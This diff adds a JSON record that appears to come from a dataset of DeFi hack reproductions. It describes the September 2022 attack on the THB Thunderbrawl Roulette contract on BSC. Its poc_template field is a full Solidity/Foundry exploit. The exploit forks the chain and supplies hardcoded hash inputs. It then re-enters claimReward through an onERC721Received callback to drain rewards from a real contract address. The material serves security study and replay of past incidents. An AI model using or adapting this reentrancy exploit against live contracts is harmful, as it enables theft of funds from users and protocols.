@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220901_thb",
+  "slug": "thb_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "THB",
+  "attack_date": "2022-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "THB - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IERC721Receiver {\n    function onERC721Received(\n        address operator,\n        address from,\n        uint256 tokenId,\n        bytes calldata data\n    ) external returns (bytes4);\n}\n\ninterface HouseWallet {\n    function winners(uint256 id, address player) external view returns (uint256);\n    function claimReward(\n        uint256 _ID,\n        address payable _player,\n        uint256 _amount,\n        bool _rewardStatus,\n        uint256 _x,\n        string memory name,\n        address _add\n    ) external;\n    function shoot(\n        uint256 random,\n        uint256 gameId,\n        bool feestate,\n        uint256 _x,\n        string memory name,\n        address _add,\n        bool nftcheck,\n        bool dystopianCheck\n    ) external payable;\n}\n\ncontract ContractTest is Test {\n    HouseWallet houseWallet = HouseWallet(0xae191Ca19F0f8E21d754c6CAb99107eD62B6fe53);\n    uint256 randomNumber = 12_345_678_000_000_000_000_000_000;\n\n    uint256 gameId = 1;\n    bool feestate = false;\n    // sha256(abi.encode(_x, name, _add)) == hashValueTwo maybe off-chain calculate\n    uint256 _x = 2_845_798_969_920_214_568_462_001_258_446;\n    string name = \"HATEFUCKINGHACKERSTHEYNEVERCANHACKTHISIHATEPREVIOUS\";\n    address _add = 0x6Ee709bf229c7C2303128e88225128784c801ce1;\n\n    bool nftcheck = true;\n    bool dystopianCheck = true;\n\n    address payable add = payable(address(this));\n    bool _rewardStatus = true;\n    // sha256(abi.encode(_x, name, _add)) == hashValue  maybe off-chain calculate\n    uint256 _x1 = 969_820_990_102_090_205_468_486;\n    string name1 = \"WELCOMETOTHUNDERBRAWLROULETTENOWYOUWINTHESHOOTINGGAME\";\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IERC721 THBR = IERC721(0x72e901F1bb2BfA2339326DfB90c5cEc911e2ba3C); // Thunderbrawl Roulette Contract\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 21_785_004);\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Attacker THBR balance before exploit\", THBR.balanceOf(address(this)));\n\n        houseWallet.shoot{value: 0.32 ether}(randomNumber, gameId, feestate, _x, name, _add, nftcheck, dystopianCheck);\n        uint256 _amount = houseWallet.winners(gameId, add);\n        houseWallet.claimReward(gameId, add, _amount, _rewardStatus, _x1, name1, _add);\n\n        emit log_named_uint(\"Attacker THBR balance after exploit\", THBR.balanceOf(address(this)));\n    }\n\n    receive() external payable {}\n\n    function onERC721Received(\n        address _operator,\n        address _from,\n        uint256 _tokenId,\n        bytes calldata _data\n    ) external payable returns (bytes4) {\n        uint256 _amount = houseWallet.winners(gameId, add);\n        if (address(houseWallet).balance >= _amount * 2) {\n            houseWallet.claimReward(gameId, add, _amount, _rewardStatus, _x1, name1, _add);\n        }\n        return this.onERC721Received.selector;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-09/THB_exp.sol",
+    "is_unlisted": true
+  }
+}
